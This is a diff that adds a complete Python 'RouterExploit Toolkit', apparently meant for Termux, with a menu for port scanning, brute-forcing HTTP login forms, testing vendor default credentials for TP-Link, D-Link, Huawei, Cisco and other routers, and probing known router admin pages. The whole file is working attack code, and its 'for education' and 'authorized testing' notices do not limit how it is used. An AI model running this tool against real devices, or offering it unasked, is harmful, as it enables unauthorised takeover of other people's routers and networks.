@@ -1,0 +1,511 @@
+
+import socket
+import requests
+import threading
+import time
+import sys
+import os
+from urllib3.exceptions import InsecureRequestWarning
+import warnings
+
+# Suppress SSL warnings
+warnings.filterwarnings("ignore", category=InsecureRequestWarning)
+
+# Default credentials untuk brute force
+DEFAULT_CREDENTIALS = {
+    'usernames': ['admin', 'root', 'user', 'administrator', 'support', 'guest'],
+    'passwords': [
+        'admin', 'password', '1234', '12345', '123456', 'password123',
+        'admin123', 'root', 'default', 'pass', '12345678', '123456789',
+        '0000', '1111', '123', 'user', 'guest', '', 'cisco', 'telnet'
+    ]
+}
+
+class NetworkUtils:
+    def __init__(self):
+        self.session = requests.Session()
+        self.session.verify = False
+        self.timeout = 10
+
+    def check_port(self, target, port):
+        """Check if port is open"""
+        try:
+            sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            sock.settimeout(3)
+            result = sock.connect_ex((target, port))
+            sock.close()
+            return result == 0
+        except:
+            return False
+
+    def scan_ports(self, target, ports):
+        """Scan multiple ports"""
+        open_ports = []
+        for port in ports:
+            if self.check_port(target, port):
+                open_ports.append(port)
+                print(f"[+] Port {port} is OPEN")
+            else:
+                print(f"[-] Port {port} is CLOSED")
+        return open_ports
+
+    def http_get(self, url):
+        """Send HTTP GET request"""
+        try:
+            response = self.session.get(url, timeout=self.timeout)
+            return response
+        except:
+            return None
+
+    def http_post(self, url, data):
+        """Send HTTP POST request"""
+        try:
+            response = self.session.post(url, data=data, timeout=self.timeout)
+            return response
+        except:
+            return None
+
+    def check_service(self, target, port):
+        """Identify service running on port"""
+        try:
+            if port == 80 or port == 8080:
+                url = f"http://{target}:{port}"
+                response = self.http_get(url)
+                if response:
+                    return "HTTP Web Service"
+            elif port == 23:
+                return "Telnet"
+            elif port == 22:
+                return "SSH"
+            elif port == 21:
+                return "FTP"
+            elif port == 443:
+                return "HTTPS"
+        except:
+            pass
+        return "Unknown"
+
+class BruteForce:
+    def __init__(self):
+        self.network = NetworkUtils()
+        self.found_credentials = []
+        self.attempts = 0
+        self.is_running = True
+
+    def http_login_bruteforce(self, target, port, login_url, username_field, password_field, usernames, passwords):
+        """HTTP Login Brute Force"""
+        print(f"\n[*] Starting HTTP brute force on {target}:{port}")
+        print(f"[*] Login URL: {login_url}")
+        print(f"[*] Username field: {username_field}")
+        print(f"[*] Password field: {password_field}")
+        print(f"[*] Total combinations: {len(usernames) * len(passwords)}")
+        
+        url = f"http://{target}:{port}{login_url}"
+        self.is_running = True
+        self.attempts = 0
+        
+        for username in usernames:
+            if not self.is_running:
+                break
+            for password in passwords:
+                if not self.is_running:
+                    break
+                    
+                self.attempts += 1
+                data = {username_field: username, password_field: password}
+                
+                try:
+                    response = self.network.http_post(url, data)
+                    if response and response.status_code == 200:
+                        # Improved success detection
+                        success_indicators = [
+                            'logout', 'status', 'dashboard', 'main', 'welcome',
+                            'wireless', 'internet', 'success', 'connected'
+                        ]
+                        
+                        page_content = response.text.lower()
+                        if any(indicator in page_content for indicator in success_indicators):
+                            print(f"\n\n[+++] SUCCESS! Credentials found: {username}:{password}")
+                            self.found_credentials.append((username, password))
+                            return True
+                    
+                    print(f"[Attempt {self.attempts}] {username}:{password}", end='\r')
+                    
+                except Exception as e:
+                    continue
+                
+                time.sleep(0.1)  # Avoid flooding
+        
+        if self.found_credentials:
+            print(f"\n[+] Found {len(self.found_credentials)} valid credential(s)")
+            return True
+        else:
+            print("\n[-] Brute force completed. No valid credentials found.")
+            return False
+
+    def stop_bruteforce(self):
+        """Stop brute force attack"""
+        self.is_running = False
+        print("\n[*] Stopping brute force...")
+
+class RouterExploit:
+    def __init__(self):
+        self.network = NetworkUtils()
+        self.bruteforce = BruteForce()
+        self.target = None
+
+    def banner(self):
+        """Display banner"""
+        print("""
+╔══════════════════════════════════════════╗
+║           RouterExploit Toolkit          ║
+║           Termux Compatible             ║
+║         Created for Education           ║
+╚══════════════════════════════════════════╝
+        """)
+
+    def clear_screen(self):
+        """Clear terminal screen"""
+        os.system('clear' if os.name == 'posix' else 'cls')
+
+    def scan_target(self, target):
+        """Scan target for open ports and services"""
+        print(f"[*] Scanning target: {target}")
+        print("[*] Common ports: 21(FTP), 22(SSH), 23(Telnet), 80(HTTP), 443(HTTPS), 8080(HTTP Alt)")
+        
+        common_ports = [21, 22, 23, 80, 443, 8080, 8443]
+        open_ports = []
+        
+        for port in common_ports:
+            if self.network.check_port(target, port):
+                open_ports.append(port)
+                service = self.network.check_service(target, port)
+                print(f"[+] Port {port} OPEN - {service}")
+            else:
+                print(f"[-] Port {port} CLOSED")
+        
+        if open_ports:
+            print(f"\n[+] Found {len(open_ports)} open ports: {open_ports}")
+        else:
+            print("\n[-] No open ports found")
+        
+        return open_ports
+
+    def quick_scan(self, target):
+        """Quick scan for common router ports"""
+        print(f"[*] Quick scanning {target} for router services...")
+        
+        router_ports = [80, 8080, 23, 22, 21]
+        open_ports = []
+        
+        for port in router_ports:
+            if self.network.check_port(target, port):
+                open_ports.append(port)
+                service = self.network.check_service(target, port)
+                print(f"[+] {service} on port {port}")
+        
+        return open_ports
+
+    def brute_force_attack(self):
+        """Main brute force attack function"""
+        if not self.target:
+            self.target = input("[?] Enter target IP address: ")
+        
+        print("\n[ Brute Force Options ]")
+        print("1. HTTP Login Form Attack")
+        print("2. Router Default Credentials")
+        print("3. Custom Attack")
+        
+        choice = input("\nSelect option: ")
+        
+        if choice == '1':
+            self.http_form_attack()
+        elif choice == '2':
+            self.router_default_attack()
+        elif choice == '3':
+            self.custom_attack()
+        else:
+            print("[-] Invalid choice")
+
+    def http_form_attack(self):
+        """HTTP form login attack"""
+        port = input("[?] Enter port (default: 80): ") or "80"
+        login_url = input("[?] Enter login URL (default: /login.html): ") or "/login.html"
+        username_field = input("[?] Enter username field name (default: username): ") or "username"
+        password_field = input("[?] Enter password field name (default: password): ") or "password"
+        
+        print("\n[*] Starting HTTP form brute force...")
+        
+        # Use threading for better responsiveness
+        def run_attack():
+            success = self.bruteforce.http_login_bruteforce(
+                self.target, int(port), login_url,
+                username_field, password_field,
+                DEFAULT_CREDENTIALS['usernames'],
+                DEFAULT_CREDENTIALS['passwords']
+            )
+            
+            if success:
+                print("\n[+++] ATTACK SUCCESSFUL!")
+                print(f"[+++] Valid credentials: {self.bruteforce.found_credentials[-1]}")
+            else:
+                print("\n[---] Attack completed without success")
+        
+        attack_thread = threading.Thread(target=run_attack)
+        attack_thread.daemon = True
+        attack_thread.start()
+        
+        print("\n[*] Attack started. Press Ctrl+C to stop.")
+        try:
+            while attack_thread.is_alive():
+                time.sleep(1)
+        except KeyboardInterrupt:
+            self.bruteforce.stop_bruteforce()
+            attack_thread.join(timeout=2)
+
+    def router_default_attack(self):
+        """Attack using common router default credentials"""
+        print("\n[*] Testing common router default credentials...")
+        
+        common_routers = {
+            'tp-link': [('admin', 'admin'), ('admin', 'password')],
+            'd-link': [('admin', ''), ('admin', 'admin')],
+            'cisco': [('admin', 'admin'), ('cisco', 'cisco')],
+            'netgear': [('admin', 'password'), ('admin', '1234')],
+            'asus': [('admin', 'admin'), ('admin', 'password')],
+            'linksys': [('admin', 'admin'), ('admin', 'password')],
+            'huawei': [('admin', 'admin'), ('telecomadmin', 'admintelecom')],
+            'zyxel': [('admin', '1234'), ('admin', 'password')]
+        }
+        
+        port = input("[?] Enter port (default: 80): ") or "80"
+        login_urls = [
+            '/login.html', '/admin', '/cgi-bin/login', '/login.cgi',
+            '/', '/index.html', '/logon.html', '/authenticate'
+        ]
+        
+        for router_type, credentials in common_routers.items():
+            print(f"\n[*] Testing {router_type} defaults...")
+            
+            for username, password in credentials:
+                for login_url in login_urls:
+                    url = f"http://{self.target}:{port}{login_url}"
+                    data = {'username': username, 'password': password}
+                    
+                    try:
+                        response = self.network.http_post(url, data)
+                        if response and response.status_code == 200:
+                            if 'logout' in response.text.lower():
+                                print(f"\n[+++] FOUND: {router_type} - {username}:{password}")
+                                return True
+                    except:
+                        pass
+        
+        print("\n[-] No default credentials worked")
+        return False
+
+    def custom_attack(self):
+        """Custom brute force attack"""
+        print("\n[*] Custom Brute Force Setup")
+        
+        # Custom usernames
+        username_input = input("[?] Enter usernames (comma separated) or press enter for default: ")
+        if username_input:
+            usernames = [u.strip() for u in username_input.split(',')]
+        else:
+            usernames = DEFAULT_CREDENTIALS['usernames']
+        
+        # Custom passwords
+        password_input = input("[?] Enter passwords (comma separated) or press enter for default: ")
+        if password_input:
+            passwords = [p.strip() for p in password_input.split(',')]
+        else:
+            passwords = DEFAULT_CREDENTIALS['passwords']
+        
+        port = input("[?] Enter port: ") or "80"
+        login_url = input("[?] Enter login URL: ") or "/login.html"
+        username_field = input("[?] Enter username field: ") or "username"
+        password_field = input("[?] Enter password field: ") or "password"
+        
+        print(f"\n[*] Custom attack parameters:")
+        print(f"    Usernames: {len(usernames)}")
+        print(f"    Passwords: {len(passwords)}")
+        print(f"    Total attempts: {len(usernames) * len(passwords)}")
+        
+        confirm = input("\n[?] Start attack? (y/n): ").lower()
+        if confirm == 'y':
+            success = self.bruteforce.http_login_bruteforce(
+                self.target, int(port), login_url,
+                username_field, password_field,
+                usernames, passwords
+            )
+            
+            if success:
+                print("\n[+++] SUCCESS!")
+            else:
+                print("\n[---] No success")
+
+    def check_vulnerabilities(self):
+        """Check for common router vulnerabilities"""
+        if not self.target:
+            self.target = input("[?] Enter target IP: ")
+        
+        print(f"\n[*] Scanning {self.target} for common vulnerabilities...")
+        
+        # Test for default pages
+        default_pages = [
+            '/cgi-bin/luci', '/userRpm/LoginRpm.htm', '/admin', 
+            '/router-info.html', '/status.html', '/info.html'
+        ]
+        
+        for page in default_pages:
+            url = f"http://{self.target}:80{page}"
+            response = self.network.http_get(url)
+            if response and response.status_code == 200:
+                print(f"[+] Found accessible page: {page}")
+        
+        # Test for common exploits
+        print("\n[*] Testing for common router exploits...")
+        
+        # TP-Link test
+        tplink_url = f"http://{self.target}/userRpm/popupSiteSurveyRpm.htm"
+        response = self.network.http_get(tplink_url)
+        if response and response.status_code == 200:
+            print("[+] Potential TP-Link device detected")
+        
+        # D-Link test
+        dlink_url = f"http://{self.target}/config/my_wireless.html"
+        response = self.network.http_get(dlink_url)
+        if response and response.status_code == 200:
+            print("[+] Potential D-Link device detected")
+
+    def show_info(self):
+        """Show tool information"""
+        print("""
+[ RouterExploit Toolkit Information ]
+
+Features:
+✓ Port Scanning
+✓ HTTP Login Brute Force
+✓ Default Credential Testing
+✓ Vulnerability Scanning
+✓ Termux Compatible
+
+Common Router Ports:
+- 80    HTTP Administration
+- 8080  HTTP Alternate
+- 23    Telnet
+- 22    SSH
+- 443   HTTPS
+
+Default Credentials Tested:
+- admin:admin
+- admin:password  
+- admin:(blank)
+- root:admin
+- support:support
+
+Note: Use only for authorized testing and education.
+        """)
+
+    def main_menu(self):
+        """Main menu"""
+        while True:
+            self.clear_screen()
+            self.banner()
+            
+            print("\n[ Main Menu ]")
+            print("1. Scan Target")
+            print("2. Quick Scan (Router Ports)")
+            print("3. Brute Force Attacks")
+            print("4. Check Vulnerabilities")
+            print("5. Set Target")
+            print("6. Tool Information")
+            print("7. Exit")
+            
+            if self.target:
+                print(f"\nCurrent Target: {self.target}")
+            
+            choice = input("\nSelect option: ")
+            
+            if choice == '1':
+                if not self.target:
+                    self.target = input("[?] Enter target IP: ")
+                self.scan_target(self.target)
+                input("\nPress Enter to continue...")
+                
+            elif choice == '2':
+                if not self.target:
+                    self.target = input("[?] Enter target IP: ")
+                self.quick_scan(self.target)
+                input("\nPress Enter to continue...")
+                
+            elif choice == '3':
+                self.brute_force_attack()
+                input("\nPress Enter to continue...")
+                
+            elif choice == '4':
+                self.check_vulnerabilities()
+                input("\nPress Enter to continue...")
+                
+            elif choice == '5':
+                self.target = input("[?] Enter target IP: ")
+                print(f"[+] Target set to: {self.target}")
+                time.sleep(1)
+                
+            elif choice == '6':
+                self.show_info()
+                input("\nPress Enter to continue...")
+                
+            elif choice == '7':
+                print("\n[*] Thank you for using RouterExploit Toolkit!")
+                print("[*] Goodbye!")
+                sys.exit()
+                
+            else:
+                print("[-] Invalid choice")
+                time.sleep(1)
+
+def check_dependencies():
+    """Check if required packages are installed"""
+    try:
+        import requests
+        print("[+] Requests module is available")
+        return True
+    except ImportError:
+        print("[-] Requests module not found")
+        print("[*] Installing dependencies...")
+        
+        # Try to install requests
+        try:
+            import subprocess
+            subprocess.check_call([sys.executable, '-m', 'pip', 'install', 'requests'])
+            print("[+] Requests installed successfully")
+            return True
+        except:
+            print("[-] Failed to install requests")
+            print("[!] Please install manually: pip install requests")
+            return False
+
+def main():
+    """Main function"""
+    # Check environment
+    if not os.path.exists('/data/data/com.termux/files/usr'):
+        print("[!] Note: This tool works best in Termux environment")
+    
+    # Check dependencies
+    if not check_dependencies():
+        print("\n[!] Some dependencies are missing. Tool may not work properly.")
+        time.sleep(2)
+    
+    try:
+        tool = RouterExploit()
+        tool.main_menu()
+    except KeyboardInterrupt:
+        print("\n[*] Exiting...")
+    except Exception as e:
+        print(f"[-] Error: {e}")
+        print("[*] Please check your installation and try again.")
+
+if __name__ == "__main__":
+    main()
